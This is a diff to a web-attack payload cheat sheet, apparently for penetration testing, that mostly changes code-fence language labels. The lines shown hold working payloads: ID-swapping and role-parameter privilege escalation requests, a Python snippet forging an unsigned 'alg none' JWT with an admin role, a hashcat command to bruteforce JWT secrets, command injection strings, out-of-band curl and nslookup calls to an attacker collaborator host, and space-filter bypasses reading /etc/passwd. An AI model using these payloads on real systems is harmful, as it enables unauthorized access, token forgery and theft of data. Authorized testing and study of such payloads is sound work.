@@ -224,7 +224,7 @@ SeLeCt * FrOm uSeRs                -- case variation
 ## IDOR / AUTH BYPASS PAYLOADS
 
 ### Horizontal Privilege Escalation
-```bash
+```text
 # Change numeric ID
 GET /api/user/123/profile → GET /api/user/124/profile
 
@@ -242,7 +242,7 @@ GET /api/orders → GET /api/orders?user_id=456
 ```
 
 ### Vertical Privilege Escalation
-```bash
+```text
 # Parameter pollution
 POST /api/user/update
 {"role": "admin"}
@@ -262,14 +262,15 @@ POST /api/user/update
 ## AUTHENTICATION BYPASS PAYLOADS
 
 ### JWT Attacks
-```bash
+```python
 # None algorithm
 # Decode JWT, change alg to "none", remove signature
 import base64, json
 header = base64.b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).decode().rstrip('=')
 payload = base64.b64encode(json.dumps({"sub":"1","role":"admin"}).encode()).decode().rstrip('=')
 token = f"{header}.{payload}."
-
+```
+```bash
 # Secret bruteforce
 hashcat -a 0 -m 16500 jwt.txt ~/wordlists/rockyou.txt
 ```
@@ -327,7 +328,7 @@ curl -s -X POST https://target.com/api/login \
 ## COMMAND INJECTION PAYLOADS
 
 ### Basic Detection
-```bash
+```text
 ; id
 | id
 ` id `
@@ -341,7 +342,7 @@ $(sleep 5)
 ```
 
 ### Blind OOB (out-of-band confirmation)
-```bash
+```text
 ; curl https://attacker.burpcollaborator.net
 ; nslookup attacker.burpcollaborator.net
 $(nslookup attacker.burpcollaborator.net)
@@ -350,7 +351,7 @@ $(nslookup attacker.burpcollaborator.net)
 ```
 
 ### Bypass Techniques
-```bash
+```text
 # Bypass space filter
 ;{cat,/etc/passwd}
 ;cat${IFS}/etc/passwd
